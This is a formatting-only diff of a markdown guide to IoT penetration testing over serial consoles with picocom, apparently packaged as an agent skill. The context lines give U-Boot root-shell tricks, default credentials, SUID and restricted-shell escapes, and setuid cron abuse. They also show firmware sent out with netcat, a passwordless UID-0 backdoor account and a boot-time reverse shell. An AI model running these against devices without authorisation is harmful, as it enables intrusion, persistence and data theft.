@@ -9,6 +9,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
 **Steps**:
 
 1. **Identify the serial device**:
+
    ```bash
    # Check for USB serial devices
    ls -l /dev/ttyUSB* /dev/ttyACM*
@@ -18,6 +19,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
    ```
 
 2. **Connect with picocom**:
+
    ```bash
    # Start with defaults (115200 baud, /dev/ttyUSB0)
    picocom -b 115200 --nolock --echo --logfile device_session.log /dev/ttyUSB0
@@ -29,6 +31,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
    - If you get a shell, start enumeration
 
 4. **Basic enumeration commands**:
+
    ```bash
    # Who am I?
    id
@@ -51,6 +54,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
    ```
 
 5. **BusyBox Detection** (most IoT devices):
+
    ```bash
    # Most IoT shells use BusyBox - a minimal Unix toolkit
    # Check what you're working with:
@@ -68,6 +72,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
 **Steps**:
 
 1. **Connect and watch boot process**:
+
    ```bash
    picocom -b 115200 --nolock --echo /dev/ttyUSB0
    ```
@@ -77,6 +82,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
    - Press Space or Enter quickly to interrupt
 
 3. **Explore U-Boot environment**:
+
    ```
    U-Boot> printenv
    U-Boot> help
@@ -84,18 +90,21 @@ This file contains practical examples of using the picocom skill for IoT penetra
    ```
 
 4. **Modify boot arguments to gain root shell**:
+
    ```
    U-Boot> setenv bootargs "${bootargs} init=/bin/sh"
    U-Boot> boot
    ```
 
    Or alternatively:
+
    ```
    U-Boot> setenv bootargs "${bootargs} single"
    U-Boot> boot
    ```
 
 5. **Once booted with init=/bin/sh**:
+
    ```bash
    # Mount root filesystem as read-write
    mount -o remount,rw /
@@ -111,6 +120,7 @@ This file contains practical examples of using the picocom skill for IoT penetra
 **Scenario**: Device boots to a login prompt, but you don't know the credentials.
 
 **Method 1: Bootloader modification (if available)**:
+
 ```
 # In U-Boot:
 setenv bootargs "${bootargs} init=/bin/sh"
@@ -122,6 +132,7 @@ boot
 ```
 
 **Method 2: Default credentials**:
+
 ```
 # Common IoT default credentials to try:
 root : root
@@ -134,6 +145,7 @@ support : support
 ```
 
 **Method 3: Password file examination (if you get any access)**:
+
 ```bash
 # Check if shadow file is readable (misconfig)
 cat /etc/shadow
@@ -148,11 +160,13 @@ find / -name "*password*" -type f 2>/dev/null
 **Scenario**: You have shell access but as a limited user, need root.
 
 **Check for SUID binaries**:
+
 ```bash
 find / -perm -4000 -type f 2>/dev/null
 ```
 
 Common exploitable SUID binaries:
+
 ```bash
 # If find has SUID:
 find /etc -exec /bin/sh \;
@@ -172,6 +186,7 @@ perl -e 'exec "/bin/sh";'
 ```
 
 **Check sudo permissions**:
+
 ```bash
 sudo -l
 
@@ -181,6 +196,7 @@ sudo -l
 ```
 
 **Check for writable cron jobs**:
+
 ```bash
 ls -la /etc/cron*
 crontab -l
@@ -197,6 +213,7 @@ echo '* * * * * /bin/sh -c "chmod u+s /bin/sh"' >> /etc/crontab
 **Scenario**: You have root access and want to extract firmware for offline analysis.
 
 **Step 1: Identify flash partitions**:
+
 ```bash
 # Check MTD partitions (most common on embedded devices)
 cat /proc/mtd
@@ -210,6 +227,7 @@ cat /proc/mtd
 ```
 
 **Step 2: Dump partitions**:
+
 ```bash
 # Create mount point for USB storage (if available)
 mkdir /mnt/usb
@@ -230,6 +248,7 @@ nc 192.168.1.100 4444 < /tmp/rootfs.bin
 ```
 
 **Step 3: Offline analysis**:
+
 ```bash
 # On your analysis machine:
 # Use binwalk to analyze the firmware
@@ -254,6 +273,7 @@ extract-firmware.sh rootfs.bin
 **Scenario**: You have root access and want to maintain access for further testing.
 
 **Method 1: SSH Access**:
+
 ```bash
 # Check if SSH/Dropbear is installed
 which sshd dropbear
@@ -275,6 +295,7 @@ update-rc.d dropbear enable
 ```
 
 **Method 2: Backdoor User Account**:
+
 ```bash
 # Add a user with UID 0 (root equivalent)
 echo "backdoor:x:0:0:Backdoor:/root:/bin/sh" >> /etc/passwd
@@ -287,6 +308,7 @@ echo "backdoor::0:0:Backdoor:/root:/bin/sh" >> /etc/passwd
 ```
 
 **Method 3: Reverse Shell on Boot**:
+
 ```bash
 # Add to startup script
 echo '#!/bin/sh' > /etc/init.d/S99backdoor
@@ -302,6 +324,7 @@ chmod +x /etc/init.d/S99backdoor
 **Scenario**: You get shell access but it's a restricted/limited shell.
 
 **Identify the restriction**:
+
 ```bash
 echo $SHELL
 echo $PATH
@@ -311,6 +334,7 @@ which bash sh
 **Common escape techniques**:
 
 1. **Via editors**:
+
    ```bash
    # Vi/Vim escape
    vi /etc/passwd
@@ -323,6 +347,7 @@ which bash sh
    ```
 
 2. **Via pagers**:
+
    ```bash
    # Less escape
    less /etc/passwd
@@ -334,6 +359,7 @@ which bash sh
    ```
 
 3. **Via scripting languages**:
+
    ```bash
    # Python
    python -c 'import os; os.system("/bin/sh")'
@@ -349,6 +375,7 @@ which bash sh
    ```
 
 4. **Via system commands**:
+
    ```bash
    # Find
    find / -name anything -exec /bin/sh \;
@@ -361,6 +388,7 @@ which bash sh
    ```
 
 5. **Via environment manipulation**:
+
    ```bash
    # If you can modify PATH
    export PATH=/bin:/usr/bin:/sbin:/usr/sbin
@@ -409,20 +437,26 @@ grep -r "api_key" /var/www/ 2>/dev/null
 ## Tips and Tricks
 
 ### Baud Rate Detection
+
 If you see garbled output, systematically try common baud rates:
+
 ```bash
 # Common rates in order of likelihood:
 115200, 57600, 38400, 19200, 9600, 230400, 460800, 921600
 ```
 
 ### Logging Everything
+
 Always log your session for documentation and later analysis:
+
 ```bash
 picocom -b 115200 --nolock --logfile pentest_$(date +%Y%m%d_%H%M%S).log /dev/ttyUSB0
 ```
 
 ### Multiple Serial Connections
+
 If you need to monitor boot process and interact:
+
 ```bash
 # Terminal 1: Monitor and log
 picocom -b 115200 --nolock --logfile boot.log /dev/ttyUSB0
@@ -432,7 +466,9 @@ echo "command" > /dev/ttyUSB0
 ```
 
 ### Recovering from Broken Console
+
 If console becomes unresponsive:
+
 ```bash
 # Send Ctrl-C
 echo -ne '\003' > /dev/ttyUSB0
@@ -445,7 +481,9 @@ reset
 ```
 
 ### Finding UART Pins on PCB
+
 If you need to locate UART on a device PCB:
+
 1. Look for 3-5 pin headers (usually GND, TX, RX, VCC)
 2. Use multimeter to find GND (continuity to ground plane)
 3. Power on device and use logic analyzer or multimeter to find TX (data output)
